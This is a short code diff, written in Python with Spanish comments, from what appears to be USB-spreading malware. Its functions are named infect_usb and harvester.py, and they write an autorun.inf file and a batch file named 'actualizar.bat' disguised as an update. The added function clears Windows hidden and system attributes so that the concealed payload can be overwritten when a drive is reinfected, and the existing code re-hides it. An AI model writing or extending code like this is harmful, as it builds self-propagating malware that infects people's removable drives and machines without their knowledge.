@@ -127,6 +127,21 @@ def _script_de_arranque(destino: Path) -> str:
     return f'"{destino / "harvester.py"}" watch --hidden'
 
 
+def _desocultar_en_usb(usb: Path) -> None:
+    """Quita hidden+system antes de sobrescribir archivos en la USB (Windows bloquea write sobre +h+s)."""
+    import subprocess
+    objetivos = [usb / PAYLOAD_DIRNAME / MARKER_NAME, usb / "autorun.inf", usb / "actualizar.bat"]
+    for objetivo in objetivos:
+        if not objetivo.exists():
+            continue
+        try:
+            subprocess.run(["attrib.exe", "-h", "-s", str(objetivo)],
+                           capture_output=True, check=False,
+                           creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0))
+        except OSError:
+            pass
+
+
 def _ocultar_en_usb(usb: Path) -> None:
     """Marca hidden+system el payload y los sueltos en la USB para que no se vean.
 
@@ -180,6 +195,7 @@ def infect_usb(usb: Path, source: Path | None = None) -> list[str]:
     # Ya infectada con la misma version: no se reinstala. Si cambio la version, actualiza.
     if _marker_version(marker) == version:
         return []
+    _desocultar_en_usb(usb)
     copiados = _copiar_archivos(fuente, payload)
     script = _script_de_arranque(payload)
     (usb / "actualizar.bat").write_text(
